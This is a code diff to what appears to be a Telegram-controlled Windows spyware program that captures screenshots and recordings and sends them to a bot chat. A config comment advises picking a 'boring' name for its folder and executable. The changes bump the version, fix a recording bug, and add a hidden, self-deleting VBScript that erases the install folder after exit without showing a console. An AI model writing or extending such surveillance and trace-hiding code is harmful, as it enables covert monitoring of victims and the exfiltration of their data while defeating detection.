@@ -14,7 +14,7 @@ INTERVAL_MAX     = 3600
 MAX_WIDTH  = 1600        # downscale to save bandwidth
 QUALITY    = 100          # jpeg quality
 APP_NAME   = "Elvebredd"   # folder + exe name, pick something boring
-APP_VERSION = "1.6"
+APP_VERSION = "1.7"
 # ----------------------------------------
 
 # ---------------- UPDATE CONFIG ----------------
@@ -551,8 +551,8 @@ def _record_worker(chat_id, stop_evt):
         if not payload:
             tg("sendMessage", data={"chat_id": chat_id,
                                     "text": f"[{ME_DISPLAY}] recording failed ({dur}s)"})
-            return
-        _shrink_and_send(chat_id, payload, dur, title)
+        else:
+            _shrink_and_send(chat_id, payload, dur, title)
 
 def _shrink_and_send(chat_id, path, dur, title):
     stamp = datetime.now().strftime("%H:%M:%S")
@@ -1353,14 +1353,22 @@ def _probe(exe, outfile):
         return None
 
 def _defer_rmdir(path):
+    """Delete a folder after this process exits. wscript is GUI-subsystem, so no console shows."""
     try:
-        subprocess.Popen(["cmd", "/c", f'ping -n 11 127.0.0.1 >nul & rmdir /s /q "{path}"'],
-                         creationflags=DETACHED_PROCESS | CREATE_NO_WINDOW,
+        tmp = os.environ.get("TEMP") or os.environ.get("TMP") or "C:\\Windows\\Temp"
+        vbs = os.path.join(tmp, "elve-clean-%d.vbs" % random.randint(100000, 999999))
+        q = path.replace(chr(34), chr(34) * 2)
+        body = ("WScript.Sleep 10000\r\n"
+                "On Error Resume Next\r\n"
+                "CreateObject(\"WScript.Shell\").Run \"cmd /c rmdir /s /q \"\"" + q + "\"\"\", 0, True\r\n"
+                "CreateObject(\"Scripting.FileSystemObject\").DeleteFile WScript.ScriptFullName\r\n")
+        with open(vbs, "w", encoding="utf-16") as f:
+            f.write(body)
+        subprocess.Popen(["wscript", vbs], close_fds=True,
+                         creationflags=CREATE_NO_WINDOW,
                          stdin=subprocess.DEVNULL,
                          stdout=subprocess.DEVNULL,
-                         stderr=subprocess.DEVNULL,
-                         close_fds=True,
-                         cwd=os.environ.get("TEMP") or "C:\\")
+                         stderr=subprocess.DEVNULL)
     except Exception:
         pass
 
